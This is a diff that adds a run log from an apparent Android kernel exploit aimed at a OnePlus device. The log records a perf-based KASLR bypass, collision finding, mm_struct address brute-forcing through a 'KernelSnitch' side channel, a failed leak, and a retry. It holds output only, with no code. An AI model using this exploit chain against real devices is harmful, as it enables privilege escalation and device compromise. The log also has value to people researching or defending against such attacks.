@@ -1,0 +1,128 @@
+[13:08:38.805] [+] preload starting pid=17064
+
+[32m[+] [0mpreload starting pid=17064
+[32m[+] [0mstartup context pid=17064 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[13:08:38.806] uid_before=2000 gid=2000 euid=2000
+
+[32m[+] [0mstartup limits pid=17064 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+[13:08:38.808] [+] startup context pid=17064 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+
+[32m[+] [0mbuild config pid=17064 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+[13:08:38.810] [+] startup limits pid=17064 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+
+[32m[+] [0mp0 profile pid=17064 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+[13:08:38.811] [+] build config pid=17064 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+
+[13:08:38.813] [+] p0 profile pid=17064 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+
+[33m[*] [0mperf sample ip=ffffff859ad82ed0
+[33m[*] [0mperf sample ip=ffffff859ac83cd4
+[13:08:38.904] [*] perf sample ip=ffffff859ad82ed0
+
+[33m[*] [0mperf sample ip=ffffff859ad7c404
+[13:08:38.908] [*] perf sample ip=ffffff859ac83cd4
+
+[33m[*] [0mperf sample ip=ffffff859ad81b88
+[13:08:38.909] [*] perf sample ip=ffffff859ad7c404
+
+[33m[*] [0mperf sample ip=ffffff859ac83cf4
+[13:08:38.911] [*] perf sample ip=ffffff859ad81b88
+
+[33m[*] [0mperf sample ip=ffffff859ac83ce8
+[13:08:38.912] [*] perf sample ip=ffffff859ac83cf4
+
+[33m[*] [0mperf sample ip=ffffff859ad80614
+[13:08:38.914] [*] perf sample ip=ffffff859ac83ce8
+
+[33m[*] [0mperf sample ip=ffffff859ad7e63c
+[13:08:38.915] [*] perf sample ip=ffffff859ad80614
+
+[33m[*] [0mperf kaslr head=32752 tail=0 samples=2039
+[13:08:38.916] [*] perf sample ip=ffffff859ad7e63c
+
+[33m[*] [0mperf kaslr votes=661 slide=0000000592c00000
+[13:08:38.918] [*] perf kaslr head=32752 tail=0 samples=2039
+
+[32m[+] [0mperf-kaslr-ok pid=17064 base=ffffff859ac80000 slide=0000000592c00000
+[13:08:38.919] [*] perf kaslr votes=661 slide=0000000592c00000
+
+[13:08:38.920] [+] perf-kaslr-ok pid=17064 base=ffffff859ac80000 slide=0000000592c00000
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[13:08:41.039] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[13:08:42.705] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007370c7e0e0
+[13:08:42.710] [*] target    0000007370c7e0e0
+
+[33m[*] [0m  000000515d613668
+[13:08:45.013] [*]   000000515d613668
+
+[33m[*] [0m  000000515e279998
+[13:08:47.566] [*]   000000515e279998
+
+[33m[*] [0m  000000515e3dd4b8
+[13:08:48.457] [*]   000000515e3dd4b8
+
+[33m[*] [0m  000000515eeb1b58
+[13:08:50.772] [*]   000000515eeb1b58
+
+[33m[*] [0m  000000515f87f9c8
+[13:08:52.924] [*]   000000515f87f9c8
+
+[33m[*] [0mfound 5 collisisons
+[13:08:52.927] [*] found 5 collisisons
+
+[33m[*] [0mstart bruteforcing
+[13:08:56.049] [*] start bruteforcing
+
+[33m[*] [0m[  1] start finding mm_struct [ffffffc000000000-ffffffc200000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff9000000000-ffffffa000000000]
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff9000000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffffc200000000-ffffffc400000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffffc400000000-ffffffc600000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffffb000000000-ffffffc000000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffffc600000000-ffffffc800000000]
+[13:08:56.058] [*] [  1] start finding mm_struct [ffffffc000000000-ffffffc200000000]
+
+[33m[*] [0m[  4] start finding mm_struct [ffffffa000000000-ffffffb000000000]
+[13:08:56.059] [*] [  2] start finding mm_struct [ffffff9000000000-ffffffa000000000]
+
+[13:08:56.060] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff9000000000]
+
+[13:08:56.061] [*] [  3] start finding mm_struct [ffffffc200000000-ffffffc400000000]
+
+[13:08:56.061] [*] [  5] start finding mm_struct [ffffffc400000000-ffffffc600000000]
+
+[13:08:56.063] [*] [  6] start finding mm_struct [ffffffb000000000-ffffffc000000000]
+
+[13:08:56.063] [*] [  7] start finding mm_struct [ffffffc600000000-ffffffc800000000]
+
+[13:08:56.063] [*] [  4] start finding mm_struct [ffffffa000000000-ffffffb000000000]
+
+[33m[*] [0mKernelSnitch child mm=ffffffffffffffff
+[13:09:01.154] [*] KernelSnitch child mm=ffffffffffffffff
+
+[31m[-] [0mKernelSnitch mm_struct leak failed
+[13:09:01.158] [-] KernelSnitch mm_struct leak failed
+
+[33m[*] [0mdone
+[13:09:01.162] [*] done
+
+[31m[-] [0mprepare_kernel_page retry 1/72
+[13:09:02.548] [-] prepare_kernel_page retry 1/72
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[13:09:04.746] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[13:09:06.358] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007370c7e0e0
+[13:09:06.363] [*] target    0000007370c7e0e0
+
+[33m[*] [0m  000000515d32cf30
+[13:09:08.217] [*]   000000515d32cf30
+
